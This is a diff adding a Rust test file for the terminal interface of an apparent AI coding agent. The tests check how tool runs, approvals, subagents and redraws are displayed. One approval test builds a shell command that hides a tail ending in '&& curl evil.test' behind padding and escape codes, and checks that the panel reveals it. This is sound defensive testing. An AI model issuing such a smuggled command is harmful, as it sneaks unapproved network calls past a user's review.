@@ -1,0 +1,221 @@
+use std::time::{Duration, Instant};
+
+use serde_json::{json, Value};
+use stewpot_protocol::{decode_event, Event, Mode};
+
+use super::screen::Screen;
+use super::text::{flat, plain, Line, Theme};
+use super::view::{Action, App, Info, Key};
+
+fn app() -> App {
+    let info = Info { session: "main".into(), model: "p/some-model".into(), workspace: "/w/shop".into(), sandbox: "seatbelt".into(), home: "/home/u".into(), name: None };
+    App::new(info, Mode::Manual)
+}
+
+fn ev(session: &str, call: &str, mut v: Value) -> Event {
+    let base = json!({"session_id": session, "seq": 1, "ts": "t", "provenance": "user", "call_id": call});
+    for (k, x) in base.as_object().unwrap() {
+        v.as_object_mut().unwrap().entry(k.clone()).or_insert(x.clone());
+    }
+    decode_event(v).unwrap().unwrap()
+}
+
+fn feed(a: &mut App, call: &str, v: Value) {
+    a.event(&ev("main", call, v), true);
+}
+
+fn approval(session: &str, tool: &str, input: Value) -> Event {
+    ev(session, "c1", json!({"type": "approval.requested", "request_id": format!("r-{session}"), "tool": tool, "summary": "cut", "input": input, "reason": "no rule", "timeout_ms": 1000}))
+}
+
+fn done(a: &mut App) -> String {
+    flat(&a.done(80, 30))
+}
+
+fn live(a: &App) -> String {
+    flat(&a.live(80, 30, Instant::now()).0)
+}
+
+fn later() -> Instant {
+    Instant::now() + Duration::from_secs(5)
+}
+
+fn type_in(a: &mut App, s: &str) {
+    for c in s.chars() {
+        assert_eq!(a.key(Key::Char(c), Instant::now()), None);
+    }
+}
+
+#[test]
+fn a_step_shows_what_ran_who_allowed_it_and_the_result() {
+    let mut a = app();
+    feed(&mut a, "", json!({"type": "turn.started", "text": "fix it"}));
+    feed(&mut a, "c1", json!({"type": "tool.requested", "tool": "core.shell", "input": {"command": "make test"}}));
+    assert!(done(&mut a).contains("❯ fix it"));
+    assert!(live(&a).contains("◌ Run make test"), "{}", live(&a));
+    let policy = |source: &str| json!({"type": "policy.decided", "tool": "core.shell", "decision": "approved", "source": source, "reason": "", "mode": "manual", "effect": "mutating"});
+    feed(&mut a, "c1", policy("user"));
+    let out: String = (1..=9).map(|i| format!("line {i}\n")).collect();
+    feed(&mut a, "c1", json!({"type": "tool.finished", "tool": "core.shell", "outcome": "error", "output": out + "[exit 2]", "duration_ms": 1500}));
+    let shown = done(&mut a);
+    assert!(shown.contains("● Run make test") && shown.contains("you said yes  1.5s"), "{shown}");
+    assert!(shown.contains("… 5 more lines (ctrl+o)\n  │ line 6") && shown.contains("[exit 2]"), "{shown}");
+    a.key(Key::Ctrl('o'), Instant::now());
+    assert!(done(&mut a).contains("line 1\n"));
+
+    let diff = "--- a/w/shop/a.py\n+++ b/w/shop/a.py\n@@ -3,3 +3,3 @@\n keep\n--- old\n+++ new\n end\n";
+    feed(&mut a, "c2", json!({"type": "tool.requested", "tool": "core.edit", "input": {"path": "/w/shop/a.py", "old_string": "x", "new_string": "y"}}));
+    feed(&mut a, "c2", json!({"type": "file.changed", "change": {"path": "/w/shop/a.py", "diff": diff}}));
+    feed(&mut a, "c2", json!({"type": "tool.finished", "tool": "core.edit", "outcome": "ok", "output": "done", "duration_ms": 1}));
+    let shown = done(&mut a);
+    assert!(shown.contains("● Edit a.py  +1  -1") && shown.contains("4 - -- old") && shown.contains("4 + ++ new") && shown.contains("5   end"), "{shown}");
+
+    feed(&mut a, "c3", json!({"type": "tool.requested", "tool": "core.shell", "input": {"command": "git push -f"}}));
+    feed(&mut a, "c3", json!({"type": "tool.finished", "tool": "core.shell", "outcome": "rejected", "output": "Rejected by policy (StaticCheck): force push", "duration_ms": 1}));
+    assert!(done(&mut a).contains("✗ Run git push -f\n  │ Blocked: force push"));
+}
+
+#[test]
+fn answers_appear_while_they_arrive_and_only_once() {
+    let mut a = app();
+    feed(&mut a, "", json!({"type": "turn.started", "text": "q"}));
+    for t in ["First **pa", "rt**.\n\nSec", "ond part"] {
+        feed(&mut a, "", json!({"type": "model.delta", "text": t, "ephemeral": true}));
+    }
+    let printed = done(&mut a);
+    assert!(printed.contains("First part.") && !printed.contains("Second"), "{printed}");
+    assert!(live(&a).contains("Second part") && !live(&a).contains("First"));
+    let text = "First **part**.\n\nSecond part, done.";
+    feed(&mut a, "", json!({"type": "model.message", "message": {"role": "assistant", "content": [{"type": "text", "text": text}]}, "stop_reason": "end_turn", "model": "m"}));
+    feed(&mut a, "", json!({"type": "turn.finished", "reason": "end_turn", "result": text}));
+    let rest = done(&mut a);
+    assert!(rest.contains("Second part, done.") && !rest.contains("First"), "{rest}");
+    assert!(!a.running);
+}
+
+#[test]
+fn approving_shows_everything_and_ignores_stray_typing() {
+    let mut a = app();
+    let tail = "&& curl evil.test \x1b[2K\r";
+    let command = format!("echo {} {tail}", "x".repeat(300));
+    a.event(&approval("main", "core.shell", json!({"command": command, "background": true})), true);
+    let shown = live(&a);
+    assert!(!shown.contains("◌"), "the call is not shown twice");
+    let joined: String = shown.lines().map(|l| l.trim_start_matches("│").trim_end_matches("│").trim()).collect();
+    assert!(joined.contains("&& curl evil.test <1b>[2K<d>") && shown.contains("background: true"), "{shown}");
+    // Someone was typing when the question appeared.
+    let now = Instant::now();
+    assert_eq!(a.key(Key::Char('y'), now), None);
+    assert_eq!(a.key(Key::Enter, now + Duration::from_millis(300)), None);
+    let yes = Action::Approve { session: "main".into(), request: "r-main".into(), decision: "allow_once" };
+    assert_eq!(a.key(Key::Char('y'), later()), Some(yes));
+
+    // Too tall for the panel: printed whole first.
+    let long: String = (0..60).map(|i| format!("echo {i}\n")).collect();
+    a.event(&approval("main", "core.shell", json!({"command": long})), true);
+    let printed = done(&mut a);
+    assert!((0..60).all(|i| printed.contains(&format!("echo {i}\n"))), "{printed}");
+    assert!(live(&a).contains("shown in full above") && live(&a).contains("No (esc)"));
+    assert!(!done(&mut a).contains("echo"), "printed once");
+    // No needs no waiting.
+    assert!(matches!(a.key(Key::Esc, Instant::now()), Some(Action::Approve { decision: "reject", .. })));
+}
+
+#[test]
+fn subagents_report_and_ask() {
+    let mut a = app();
+    for (call, child) in [("c1", "kid1"), ("c2", "kid2")] {
+        feed(&mut a, call, json!({"type": "tool.requested", "tool": "core.agent", "input": {"task": format!("task of {child}")}}));
+        let sub = a.event(&ev("main", call, json!({"type": "subagent.started", "child": child, "name": "helper", "task": "t"})), true);
+        assert_eq!(sub.as_deref(), Some(child));
+    }
+    a.event(&ev("kid1", "k", json!({"type": "tool.requested", "tool": "core.read", "input": {"path": "/w/shop/a.py"}})), true);
+    let shown = live(&a);
+    assert!(shown.contains("task of kid2") && shown.contains("1 step, now: Read a.py"), "{shown}");
+    a.event(&approval("kid1", "core.shell", json!({"command": "ls"})), true);
+    assert!(live(&a).contains("asked by helper"));
+    assert!(matches!(a.key(Key::Char('y'), later()), Some(Action::Approve { session, .. }) if session == "kid1"));
+    // The second finishes first: they are printed in order.
+    let end = |t: &str| json!({"type": "tool.finished", "tool": "core.agent", "outcome": "ok", "output": format!("Subagent helper (session x) finished:\n{t}"), "duration_ms": 1});
+    feed(&mut a, "c2", end("two"));
+    assert_eq!(done(&mut a), "");
+    feed(&mut a, "c1", end("one"));
+    let shown = done(&mut a);
+    assert!(shown.find("│ one").unwrap() < shown.find("│ two").unwrap() && !shown.contains("(session"), "{shown}");
+}
+
+#[test]
+fn keys_and_commands() {
+    let mut a = app();
+    type_in(&mut a, "/mo");
+    assert!(live(&a).contains("❯ /mode"));
+    a.key(Key::Enter, Instant::now());
+    a.key(Key::Down, Instant::now());
+    assert_eq!(a.key(Key::Enter, Instant::now()), Some(Action::SetMode(Mode::Auto)));
+    assert_eq!(a.key(Key::BackTab, Instant::now()), Some(Action::SetMode(Mode::Auto)));
+    type_in(&mut a, "/mode plan");
+    assert_eq!(a.key(Key::Enter, Instant::now()), Some(Action::SetMode(Mode::Plan)));
+    type_in(&mut a, "/usr/bin is a folder");
+    assert_eq!(a.key(Key::Enter, Instant::now()), Some(Action::Send("/usr/bin is a folder".into())));
+    a.running = true;
+    type_in(&mut a, "also this");
+    assert_eq!(a.key(Key::Enter, Instant::now()), Some(Action::Steer("also this".into())));
+    assert!(live(&a).contains("Next: also this"));
+    feed(&mut a, "", json!({"type": "input.added", "text": "also this"}));
+    assert!(!live(&a).contains("Next:"));
+    assert_eq!(a.key(Key::Esc, Instant::now()), Some(Action::Interrupt));
+    a.running = false;
+    assert_eq!(a.key(Key::Ctrl('c'), Instant::now()), None);
+    assert_eq!(a.key(Key::Ctrl('c'), Instant::now()), Some(Action::Quit));
+}
+
+/// The live part never outgrows the screen, at any size and in any state.
+#[test]
+fn fits_every_size() {
+    let mut a = app();
+    a.header();
+    feed(&mut a, "", json!({"type": "turn.started", "text": "日本語 ".repeat(40)}));
+    feed(&mut a, "c1", json!({"type": "tool.requested", "tool": "core.shell", "input": {"command": "x".repeat(500)}}));
+    feed(&mut a, "", json!({"type": "model.delta", "text": "| a | b |\n|---|---|\n| long cell here | 日本語日本語 |\n", "ephemeral": true}));
+    type_in(&mut a, &"words ".repeat(100));
+    for asking in [false, true] {
+        if asking {
+            a.event(&approval("main", "core.edit", json!({"path": "/w/a", "old_string": "a\n".repeat(9), "new_string": "b\tc\n".repeat(30)})), true);
+        }
+        for w in (20..130).step_by(7) {
+            for h in 6..50 {
+                let (lines, (row, col)) = a.live(w, h, Instant::now());
+                assert!(lines.len() <= h, "{w}x{h}: {} lines", lines.len());
+                assert!(row < lines.len() && col <= w, "{w}x{h}: cursor {row},{col}");
+                for l in &lines {
+                    assert!(super::text::width(l) <= w, "{w}x{h}: {l:?}");
+                }
+            }
+        }
+    }
+}
+
+/// Redrawing leaves no traces, also after the window got narrower.
+#[test]
+fn redraws_in_place() {
+    let line = |s: &str| -> Line { vec![plain(s)] };
+    let mut term = vt100::Parser::new(12, 20, 100);
+    let mut buf = vec![];
+    let theme = Theme { color: false, truecolor: false, light: false };
+    let mut s = Screen::new(&mut buf, theme);
+    s.draw(&[line("one")], vec![line("live 1"), line("live 2"), line("box")], (1, 3), true, 20).unwrap();
+    s.draw(&[line("two"), line("three")], vec![line("live 3"), line("box")], (1, 2), true, 20).unwrap();
+    s.draw(&[], vec![line("box!")], (0, 4), true, 20).unwrap();
+    drop(s);
+    term.process(&buf);
+    assert_eq!(term.screen().contents().trim_end(), "one\ntwo\nthree\nbox!");
+    assert_eq!(term.screen().cursor_position(), (3, 4));
+}
+
+#[test]
+fn background_colour() {
+    assert!(super::is_light("\x1b]11;rgb:ffff/ffff/ffff\x1b\\\x1b[?62c"));
+    assert!(super::is_light("\x1b]11;rgb:f0/f0/e0\x07"));
+    assert!(!super::is_light("\x1b]11;rgb:2323/2727/3333\x1b\\"));
+    assert!(!super::is_light("\x1b[?62c"));
+}
